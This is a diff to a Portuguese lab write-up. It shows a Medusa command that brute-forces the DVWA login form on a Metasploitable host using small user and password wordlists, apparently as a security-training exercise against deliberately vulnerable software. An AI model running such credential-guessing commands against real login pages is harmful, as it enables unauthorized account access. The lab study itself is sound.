@@ -24,7 +24,7 @@ echo -e '123456\npassword\nqwerty\nmsfadmin' > pass2.txt
 ## Utilização do Medusa
 Foi utilizada a ferramenta Medusa, por meio do módulo HTTP, para estudar os parâmetros de autenticação e as respostas retornadas pela aplicação DVWA.
 ```bash
-medusa -h ipalvo -U users.txt -P pass.txt -M http \
+medusa -h ip_metasploitable -U users.txt -P pass.txt -M http \
 -m PAGE: 'link da página (/dvwa/login.php') \
 -m FORM: 'username=^USER^&password=^PASS^&login=login'
 -m 'FAIL=Login failed' -t 6
